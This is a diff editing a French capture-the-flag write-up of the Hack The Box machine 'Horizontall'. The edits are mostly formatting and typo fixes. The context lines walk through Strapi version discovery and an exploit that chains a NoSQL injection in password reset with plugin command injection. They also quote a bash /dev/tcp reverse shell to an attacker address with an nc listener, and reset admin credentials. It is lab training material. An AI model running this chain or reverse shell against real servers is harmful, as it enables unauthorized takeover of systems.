@@ -7,9 +7,10 @@ tags: [htb, easy, strapi, laravel, nosql-injection, ssh-tunnel]
 
 ## Infos
 
-| OS    | Difficulté | IP              |
-|:------|:-----------|:----------------|
-| Linux | Easy       | 10.129.104.194  |
+- **OS :** Linux
+- **Difficulté :** Easy
+- **IP :** `10.129.104.194`
+
 ![HTB Horizontall](/assets/img/htb/horizontal/horizontal-cover.png)
 
 ## Reconnaissance
@@ -37,7 +38,9 @@ echo "10.129.104.194 horizontall.htb" | sudo tee -a /etc/hosts
 
 ## Énumération web
 
-Le site est construit en Vue.js. En ouvrant les outils de développement (F12 > Network), on repère le fichier JavaScript principal : `app.c68eb462.js`. En l'inspectant, on trouve dans la méthode `getReviews` du composant `App` un appel vers un sous-domaine caché :
+Le site est construit en Vue.js. En ouvrant les outils de développement (F12 > Network), on repère le fichier JavaScript principal : `app.c68eb462.js`.
+
+En l'inspectant, on trouve dans la méthode `getReviews` du composant `App` un appel vers un sous-domaine caché :
 
 ```javascript
 r.a.get("http://api-prod.horizontall.htb/reviews")
@@ -67,7 +70,7 @@ admin   (Status: 200) [Size: 854]
 
 ![Découverte de la page admin](/assets/img/htb/horizontal/gobuster-admin.png)
 
-On regarde les en-têtes de réponse du serveur, et deux endpoints spécifiques :
+On regarde les en-têtes de réponse du serveur et deux endpoints spécifiques :
 
 ```bash
 curl -I http://api-prod.horizontall.htb
@@ -83,7 +86,7 @@ X-Powered-By: Strapi <strapi.io>
 
 ![Identification de Strapi et de sa version](/assets/img/htb/horizontal/strapi-detection.png)
 
-Le serveur est un **Strapi CMS 3.0.0-beta.17.4**.
+Le serveur utilise **Strapi CMS 3.0.0-beta.17.4**.
 
 ## Recherche de vulnérabilités
 
@@ -100,10 +103,12 @@ Strapi CMS 3.0.0-beta.17.4 - Set Password (Unauthenticated) (Metasploit)   | nod
 
 ![Recherche d'exploits avec searchsploit](/assets/img/htb/horizontal/searchsploit.png)
 
-L'exploit **50239** correspond exactement à cette version, sans authentification nécessaire. Il combine deux failles :
+L'exploit **50239** correspond exactement à cette version et ne nécessite pas d'authentification.
 
-- une **injection NoSQL** dans la réinitialisation de mot de passe (`/admin/auth/reset-password`), qui permet de définir un nouveau mot de passe admin sans jeton valide ;
-- une **injection de commandes** dans l'installation de plugin, exploitée une fois connecté en admin, pour obtenir l'exécution de code sur le serveur.
+Il combine deux failles :
+
+- Une **injection NoSQL** dans la réinitialisation du mot de passe (`/admin/auth/reset-password`), permettant de définir un nouveau mot de passe administrateur sans jeton valide.
+- Une **injection de commandes** dans l'installation de plugin, exploitée après connexion en administrateur pour obtenir l'exécution de code sur le serveur.
 
 ## Exploitation
 
@@ -119,7 +124,7 @@ python3 stripa.py http://api-prod.horizontall.htb
 [+] Password reset was successfully
 [+] Your email is: admin@horizontall.htb
 [+] Your new credentials are: admin:SuperStrongPassword1
-[+] Your authenticated JSON Web Token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...
+[+] Your authenticated JSON Web Token: [TOKEN]
 ```
 
 ![Exécution de l'exploit Strapi](/assets/img/htb/horizontal/exploit-strapi.png)
@@ -131,14 +136,14 @@ bash -c 'bash -i >& /dev/tcp/10.10.15.104/4444 0>&1'
 ```
 
 ```text
-[+] Triggering Remote code executin
-[*] Rember this is a blind RCE don't expect to see output
+[+] Triggering Remote code execution
+[*] Remember this is a blind RCE, don't expect to see output
 ```
 
 Comme l'exécution est **aveugle**, on écoute sur la machine d'attaque :
 
 ```bash
-nc -lvn 4444
+nc -lvnp 4444
 ```
 
 ```text
@@ -224,7 +229,13 @@ uid=0(root) gid=0(root) groups=0(root)
 
 ## Ce que j'ai appris
 
-- Le JavaScript minifié d'une SPA (Vue/React) révèle souvent des endpoints ou sous-domaines internes — toujours l'inspecter via Network ou Sources.
-- Une version de CMS exposée dans les en-têtes HTTP (`X-Powered-By`) suffit pour cibler un exploit précis avec `searchsploit`.
-- Un service qui n'écoute qu'en local (`127.0.0.1`) reste exploitable via un **tunnel SSH**, sans avoir besoin d'accès direct au port.
-- Une RCE "aveugle" (sans sortie visible) nécessite de rebondir par un reverse shell pour exploiter réellement l'accès obtenu.
+- Le JavaScript minifié d'une SPA (Vue/React) peut révéler des endpoints ou sous-domaines internes. Il faut toujours l'inspecter via Network ou Sources.
+- Une version de CMS exposée dans les en-têtes HTTP (`X-Powered-By`) peut aider à identifier une vulnérabilité précise avec `searchsploit`.
+- Un service qui écoute uniquement en local (`127.0.0.1`) peut être accessible via un **tunnel SSH**.
+- Une RCE aveugle nécessite parfois un reverse shell pour obtenir un accès interactif.
+
+---
+
+**Think. Learn. Test. Improve.**
+
+*— Sh4d0w*
